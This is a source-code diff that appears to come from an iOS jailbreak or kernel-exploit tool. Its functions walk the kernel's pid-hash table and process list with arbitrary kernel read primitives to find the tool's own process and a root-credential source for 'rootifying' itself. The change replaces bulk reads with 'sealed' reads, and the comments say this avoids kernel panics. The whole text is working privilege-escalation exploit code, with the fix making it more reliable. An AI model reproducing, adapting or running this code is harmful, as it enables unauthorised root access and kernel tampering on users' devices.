@@ -386,7 +386,13 @@ static int JBFindSelfViaPidHash(uint64_t slide, uint64_t *selfProcOut,
     for (unsigned i = 0; i < JB_PIDHASH_CANDIDATE_COUNT; i++) {
         uint64_t slot = kJBPidHashCandidates[i] + slide;
         uint64_t descriptor = 0;
-        if (JBBulkRead64(slot, &descriptor) != KRWStatusOK) continue;
+        /* The descriptor is the kernel's own pid-hash state: retargeting a
+         * statistics window over it lets the kernel's stats write corrupt
+         * it (the 084432 panic - proc_find derefing a stats-tagged value).
+         * Read it through the sealed path, which never leaves a window
+         * parked over the descriptor. */
+        if (JBRead64(slot, &descriptor, logger, @"pidhash.descriptor") !=
+            KRWStatusOK) continue;
         if (!descriptor) continue;
         unsigned shift = (unsigned)((descriptor >> 48) & 0xff);
         if (shift < 32 || shift > 63) {
@@ -404,8 +410,8 @@ static int JBFindSelfViaPidHash(uint64_t slide, uint64_t *selfProcOut,
         }
         uint32_t index = JBPidHashMix(want) & (uint32_t)mask;
         uint64_t rawLink = 0;
-        if (JBBulkRead64(hashTable + (uint64_t)index * 8, &rawLink) !=
-            KRWStatusOK) {
+        if (JBRead64(hashTable + (uint64_t)index * 8, &rawLink, logger,
+                     @"pidhash.bucket") != KRWStatusOK) {
             continue;
         }
         uint64_t selfProc = 0, rootProc = 0;
@@ -415,7 +421,8 @@ static int JBFindSelfViaPidHash(uint64_t slide, uint64_t *selfProcOut,
                 break;
             }
             uint32_t pid = 0;
-            if (JBBulkRead32(link - 0x40, &pid) != KRWStatusOK) break;
+            if (JBRead32(link - 0x40, &pid, logger, @"pidhash.pid") !=
+                KRWStatusOK) break;
             if (pid == want) {
                 selfProc = link - 0xa0;
                 /* Keep walking one process deeper for a root-cred source:
@@ -428,7 +435,8 @@ static int JBFindSelfViaPidHash(uint64_t slide, uint64_t *selfProcOut,
                     rootProc, pid);
             }
             uint64_t next = 0;
-            if (JBBulkRead64(link, &next) != KRWStatusOK) break;
+            if (JBRead64(link, &next, logger, @"pidhash.next") !=
+                KRWStatusOK) break;
             rawLink = next;
         }
         if (!selfProc) {
@@ -443,14 +451,15 @@ static int JBFindSelfViaPidHash(uint64_t slide, uint64_t *selfProcOut,
                  rootPid++) {
                 uint32_t idx = JBPidHashMix(rootPid) & (uint32_t)mask;
                 uint64_t link = 0;
-                if (JBBulkRead64(hashTable + (uint64_t)idx * 8, &link) !=
-                    KRWStatusOK) continue;
+                if (JBRead64(hashTable + (uint64_t)idx * 8, &link, logger,
+                             @"pidhash.rootbucket") != KRWStatusOK) continue;
                 for (unsigned depth = 0; depth < 16 && link; depth++) {
                     uint64_t cur = JBCanonicalize39(link);
                     if (!JBIsKernelPointer(cur) || (cur & 7) != 0 ||
                         cur < 0xa0) break;
                     uint32_t pid = 0;
-                    if (JBBulkRead32(cur - 0x40, &pid) != KRWStatusOK) break;
+                    if (JBRead32(cur - 0x40, &pid, logger,
+                                 @"pidhash.rootpid") != KRWStatusOK) break;
                     if (pid == rootPid) {
                         rootProc = cur - 0xa0;
                         JBLog(logger, @"JB PIDHASH root proc 0x%016llx "
@@ -458,7 +467,8 @@ static int JBFindSelfViaPidHash(uint64_t slide, uint64_t *selfProcOut,
                         break;
                     }
                     uint64_t next = 0;
-                    if (JBBulkRead64(cur, &next) != KRWStatusOK) break;
+                    if (JBRead64(cur, &next, logger, @"pidhash.rootnext") !=
+                        KRWStatusOK) break;
                     link = next;
                 }
             }
@@ -921,14 +931,13 @@ int jb_rootify_self(jb_log_block_t logger)
      * earlier "constants absent from the kernel binary" conclusion was
      * wrong: the fmix32 constants live in XNU source, not machine code.
      * Fallback: the static allproc candidate table on sealed reads. */
-    /* The bulk session's windows here = the pid-hash table and heap proc
-     * structs - writable, low-value targets; the list heads are never
-     * touched by this path. */
-    if (krw_kread_bulk_session_begin() == KRWStatusOK) {
-        bulkSessionOpen = YES;
-    } else {
-        JBLog(logger, @"JB BULK session unavailable, falling back to sealed reads");
-    }
+    /* The pid-hash walk runs on sealed reads: its targets are the kernel's
+     * own pid-hash state (the descriptor and the hash table) - a statistics
+     * window parked over either one lets the kernel's stats write corrupt
+     * proc_find for the whole system (the 082401 and 084432 panics).  The
+     * walk is three to five sealed reads (~30 s); the bulk session opens
+     * only afterwards for the serial list walk, whose windows are heap
+     * proc structs. */
     uint64_t pidHashRoot = 0;
     status = JBFindSelfViaPidHash(info.kernelSlide, &selfProc,
                                   &pidHashRoot, logger);
@@ -940,10 +949,14 @@ int jb_rootify_self(jb_log_block_t logger)
         if (status == KRWStatusOK) {
             status = JBFindRootCredSource(allproc, &kernProc, logger);
         }
-        if (status == KRWStatusOK) {
-            status = JBFindSelfProc(allproc, &selfProc, bulkSessionOpen,
-                                    logger);
+    }
+    if (status == KRWStatusOK && !selfProc) {
+        if (krw_kread_bulk_session_begin() == KRWStatusOK) {
+            bulkSessionOpen = YES;
+        } else {
+            JBLog(logger, @"JB BULK session unavailable, falling back to sealed reads");
         }
+        status = JBFindSelfProc(allproc, &selfProc, bulkSessionOpen, logger);
     }
     if (status == KRWStatusOK) {
         status = JBResolveObjects(selfProc, &procRO, &task, &map, &pmap,
